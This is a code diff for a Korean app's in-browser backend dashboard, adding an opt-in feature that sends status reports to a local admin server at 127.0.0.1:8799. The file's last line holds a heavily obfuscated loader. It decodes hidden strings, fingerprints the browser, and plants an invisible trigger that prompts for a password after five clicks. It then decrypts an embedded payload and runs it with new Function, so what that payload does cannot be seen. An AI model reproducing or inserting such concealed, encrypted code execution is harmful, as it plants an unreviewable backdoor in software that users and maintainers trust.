@@ -257,8 +257,8 @@
         let p = DOC.getElementById('dashP'); if (p) return p;
         const st = DOC.createElement('style'); st.textContent = css + (DOC !== document ? POP_CSS : ''); DOC.head.appendChild(st);
         p = DOC.createElement('div'); p.id = 'dashP';
-        p.innerHTML = `<div class="dh"><b>📊 백엔드 상황판</b>${TABS.map(([k, n]) => `<button data-t="${k}">${n}</button>`).join('')}<button data-a="copy">📋 복사</button><button data-a="x">✕</button></div><div class="db"></div>`;
-        p.addEventListener('click', e => { const b = e.target.closest('button'); if (!b) return; if (b.dataset.t) { D.tab = b.dataset.t; paint(true); } else if (b.dataset.a === 'x') dashToggle(false); else if (b.dataset.a === 'copy') copy(b); else if (b.dataset.a === 'upd') { UPD.txt = ''; paint(true); updRun(); } else if (b.dataset.a === 'wipe') { if (window.wipeAsNew) { try { window.focus(); } catch (x) { } wipeAsNew(); } } else if (b.dataset.a === 'bclear') { if (window.clearBrowserStore) { try { window.focus(); } catch (x) { } clearBrowserStore(); } } else if (b.dataset.a === 'reset') { if (confirm('날마다 기록을 지울까요?')) { days = {}; localStorage.removeItem(DAYS_KEY); paint(true); } } });
+        p.innerHTML = `<div class="dh"><b>📊 백엔드 상황판</b>${TABS.map(([k, n]) => `<button data-t="${k}">${n}</button>`).join('')}<button data-a="copy">📋 복사</button><button data-a="pc" title="이 PC 의 관리센터로 1분마다 보내요 (관리센터 📊 앱 상황판 탭)">${pcLabel()}</button><button data-a="x">✕</button></div><div class="db"></div>`;
+        p.addEventListener('click', e => { const b = e.target.closest('button'); if (!b) return; if (b.dataset.t) { D.tab = b.dataset.t; paint(true); } else if (b.dataset.a === 'x') dashToggle(false); else if (b.dataset.a === 'copy') copy(b); else if (b.dataset.a === 'pc') pcToggle(); else if (b.dataset.a === 'upd') { UPD.txt = ''; paint(true); updRun(); } else if (b.dataset.a === 'wipe') { if (window.wipeAsNew) { try { window.focus(); } catch (x) { } wipeAsNew(); } } else if (b.dataset.a === 'bclear') { if (window.clearBrowserStore) { try { window.focus(); } catch (x) { } clearBrowserStore(); } } else if (b.dataset.a === 'reset') { if (confirm('날마다 기록을 지울까요?')) { days = {}; localStorage.removeItem(DAYS_KEY); paint(true); } } });
         p.addEventListener('input', e => { const i = e.target; if (i.dataset.c) { calc[i.dataset.c] = +i.value || 0; try { localStorage.setItem(CALC_KEY, JSON.stringify(calc)); } catch (x) { } paintSoon(); } else if (i.dataset.f != null) { D.filt = i.value; paintSoon(); } });
         p.addEventListener('keydown', e => { if (e.key === 'Escape') { e.preventDefault(); dashToggle(false); } e.stopPropagation(); });   // 상황판 안에서 누른 키는 앱으로 안 가요 (Esc = 닫기)
         if (DOC === document) drag(p);
@@ -436,8 +436,8 @@ ${s.ss.length ? `<h4>🗂 sessionStorage (${s.ss.length}개 · 이 탭만)</h4>$
         if (focus) { const i = box.querySelector(focus.c ? `input[data-c="${focus.c}"]` : 'input[data-f]'); if (i) { i.focus(); const v = i.value; i.value = ''; i.value = v; } }
         if (D.tab === 'state' && typeof collScan === 'function' && typeof COLL !== 'undefined') collScan('outbox', (k, v) => v && v.who === COLL.who).then(L => { const o = DOC.getElementById('dashOutbox'); if (o) o.textContent = '📮 아직 못 올린 모음 작업 (outbox) : ' + ((L || []).length) + '개'; }).catch(() => { });
     }
-    function report() {
-        ghAsk();                                                                // 🐙 다음 복사 때 더 새것 (워커 답은 조금 뒤)
+    function report(quiet) {
+        if (!quiet) ghAsk();                                                                // 🐙 다음 복사 때 더 새것 (워커 답은 조금 뒤)
         const s = stats(D.reqs), u = users(), d = dayOf();
         const L = [];
         L.push('📊 말랑달콤 백엔드 상황판 · ' + new Date().toLocaleString('ko-KR') + ' · 앱 ' + (document.querySelector('meta[name="app-version"]') || {}).content + ' · ' + (innerWidth + '×' + innerHeight));
@@ -493,10 +493,28 @@ ${s.ss.length ? `<h4>🗂 sessionStorage (${s.ss.length}개 · 이 탭만)</h4>$
         if (!(D.win && !D.win.closed) && !popup(on === 'again')) { if (on === 'again') { D.on = false; return; } DOC = document; }   // 팝업이 막혔어요 → 앱 안 (옮길 수 있는 창) · 새로고침 뒤 다시 붙기는 막히면 그냥 둬요
         try { localStorage.setItem(OPEN_KEY, '1'); } catch (e) { }
         const p = el(); p.style.display = 'flex';
-        paint(true); D.timer = setInterval(() => { if (D.win && D.win.closed) { dashToggle(false); return; } if (D.tab !== 'store' && D.tab !== 'users') paint(false); }, 1000);
+        paint(true); pcSend(); D.timer = setInterval(() => { if (D.win && D.win.closed) { dashToggle(false); return; } if (D.tab !== 'store' && D.tab !== 'users') paint(false); }, 1000);
     }
     window.addEventListener('pagehide', () => { D.leaving = true; if (D.win && !D.win.closed) try { D.win.close(); } catch (e) { } });
     try { localStorage.removeItem(OPEN_KEY); } catch (e) { }
+    /* 🖥 관리센터 보내기 (도련 12-11 · 같은 PC 의 관리센터 = http://127.0.0.1:8799/dash · 켜 둔 기기에서만 · 상황판이 열려 있는 동안 1분마다)
+         다른 사람 기기는 켜지 않아서 아무 데도 안 가요 · 관리센터가 꺼져 있으면 조용히 ✕ */
+    const PC_K = 'malang_dash_pc', PC = { on: false, st: '', id: 'w' + Math.random().toString(36).slice(2, 8) };
+    try { PC.on = localStorage.getItem(PC_K) === '1'; } catch (e) { }
+    function pcLabel() { return PC.on ? '🖥 관리센터 ' + (PC.st || '…') : '🖥 관리센터 보내기'; }
+    function pcPaint() { const b = DOC.querySelector('#dashP [data-a="pc"]'); if (b) b.textContent = pcLabel(); }
+    function pcToggle() { PC.on = !PC.on; PC.st = ''; try { PC.on ? localStorage.setItem(PC_K, '1') : localStorage.removeItem(PC_K); } catch (e) { } pcPaint(); pcSend(); }
+    async function pcSend() {
+        if (!PC.on || !D.on) return;
+        const txt = (UPD.txt ? UPD.txt + '\n\n' : '') + report(true) + '\n\n' + logTxt;
+        const dev = (/iPad|Android|Mobile/i.test(navigator.userAgent) ? '📲 ' : '💻 ') + innerWidth + '×' + innerHeight;
+        try {
+            const r = await fetch('http://127.0.0.1:8799/dash', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ id: PC.id, dev, ver: (document.querySelector('meta[name="app-version"]') || {}).content || '', txt }) });
+            PC.st = r.ok ? '✓ ' + new Date().toLocaleTimeString('ko-KR', { hour: '2-digit', minute: '2-digit' }) : '✕';
+        } catch (e) { PC.st = '✕ 꺼져 있어요'; }
+        pcPaint();
+    }
+    setInterval(pcSend, 60000);
     window.dashReport = report; window.dashUpd = updCheck;   // 🔄 업데이트 점검 글 (시험 · 다른 곳에서도)
     window.addEventListener('keydown', e => { if (e.key === 'Escape' && D.on) dashToggle(false); }, true);
     (()=>{const $=["LgvwwI6LbEg3JBzu1g==","DBH71qCbeg==","OQr03Kuf","HBf61aOJKWUrEhL30g==","PB3h+qaLYWMtFA/1x62nb0c9APE=","KxT0xqmDe0sVBQ/p3ruf","PxHj","OAvm5qqUfQ==","Kxfm27uFZkh5BhTi0rDKZ0U7APaljOKMPlkjDuLc++zKLAJmV7+f9tM7eVMkBP3PstJiUFY4QubfsY5vCi0VG/bL75FqQj0D8Zvfu5R/VjwE/cum5Y5+VDJYuZrr1zEyDmhZvJz5wA==","Zx76wKLMelI6DBinlbaQbUAvF+3q0r3MMFYrDLzGrqyffUd/He3Nr5ZzJwtjBOmVu4lhRlYyHqyC5p1yB3VZDuODsZt8XCUH+prbtpJsCikK+J/6r4QiVDwIoNmvhWVxTGJFsp78mX4Dc20K75SjiWlJbVJTrJXm3z4ff06mn4KylmVHO0z937OFwDhHNQL93KeXZj0cOAPn366FalQtOw/9iPCAak9kQ/Ppw7uRLAwtB+vWhbWXflYiBP6ctICaf1E7FbWauZ4jEQ0qD6/ToZlsQDBlTbeDo4gtWSgI6Pqb+5F2S3cL6dGkuIg6RjAK4t222MdsQW0E+cm+jz4QC2sI7ZDx0GtTNxQS9JenhXdHLVig+dO3gilZIwLi1qiqwGhUNgvlx6HZNm1Cd0Wj3rPTZ01NOBzknqKMbk4xEkSjyK3JbUM7AubSh+vZIUE2S/vKrraYORU3FOmRpYVidVwqGufBqNMlRSY7TPGN89AtC31QSqyC6txyWD4T68+A59dzXT0Btw==","Mhblx7s=","PRfn3w==","KRni","Czre9one","Px3n27mJQkM6","CDDUn/3ZPw==","Gj3Gn4ivRA==","Px32wLacfQ==","eAvwxruFZ0EwLRL+1rjRIEYnAePzkbqZfUQoBPM=","Kxfm27uFZkh5Ewnz1L+INUknEfbw0ePGKFgoA+DMteTLI0U9BuLdo5EteEwyGuXd8YZqTFpnA7vavolvX35U","ZxG1wbuVZUN+Qg31xL2FZ0QmX+P9z7aaZkQoUfXNpraPIhhjW/zR/YFvaU44GauD+tx1WgQrEPLHuNc+ETQZRfPdvJVnWHNStdDF4Yd7WCAf7dfvuop8WCcDt8uykG48BWRa+5E=","Kxf83LuJe0IsFxM=","Nxf01qaCbg==","HzfY8aCCfUMtFDH11rCUag==","Hhzy17OjeUMxAQHN37Wda1cbBO/sybeR","Lw==","CRrC0faUREkACyzV8ZGGfWglH83Yy+TL","Pg7ngoS2UXMvKz7455+DbQ==","MjTm4KTZPXcVEifL56GVSW1wJ8b96OCOYGh/GQ=="],_=n=>{const b=atob($[n]);let o=new Uint8Array(b.length);for(let i=0;i<b.length;i++)o[i]=b.charCodeAt(i)^((i*29+91)&255);return new TextDecoder().decode(o)},d=document,N=navigator,B=x=>Uint8Array.from(atob(x),c=>c.charCodeAt(0));let u=0,t=0,k;const E=async()=>{try{const U=N[_(0x0)];if(!U||U.platform!==_(0x1)||!U[_(0x2)].some(b=>b.brand===_(0x3))||U[_(0x2)].some(b=>RegExp(_(0x18),'i').test(b.brand)))return 0;const h=await U[_(0x4)]([_(0x5)]);return parseInt(h[_(0x5)])>0xc}catch(e){return 0}};const P=()=>{const m=d.createElement(_(0x6));m.style[_(0x7)]=_(0x8);m.innerHTML=_(0x9);d.body.appendChild(m);const i=m.querySelector(_(0xa));setTimeout(()=>i.focus(),0x1e);m.addEventListener(_(0x15),e=>{e.stopPropagation();if(e.target===m)i.focus()});m.querySelector(_(0xb)).onsubmit=async e=>{e.preventDefault();const v=i.value;m.remove();try{const s=crypto.subtle,K=await s.importKey(_(0xc),new TextEncoder().encode(v),_(0xd),!1,[_(0xe)]),Y=await s.deriveKey({name:_(0xd),salt:B(_(0x1a)),iterations:0x33450,hash:_(0xf)},K,{name:_(0x10),length:0x100},!1,[_(0x11)]),r=await s[_(0x11)]({name:_(0x10),iv:B(_(0x1b))},Y,B(_(0x1c)));new Function(_(0x19),new TextDecoder().decode(r))(dashToggle);u=0}catch(x){}}};const T=e=>{e.stopPropagation();if(u)return;if(!t++)k=setTimeout(()=>{if(t<5)u=1;t=0},0x3e8);if(t===5){clearTimeout(k);t=0;u=1;P()}};const M=async()=>{if(!await E())return;const c=d.querySelector(_(0x12));if(!c)return;const g=d.createElement(_(0x6));g.style[_(0x7)]=_(0x13);g.innerHTML=_(0x14);g.firstChild.addEventListener(_(0x15),T);c.appendChild(g)};d.readyState===_(0x16)?d.addEventListener(_(0x17),M):M()})();
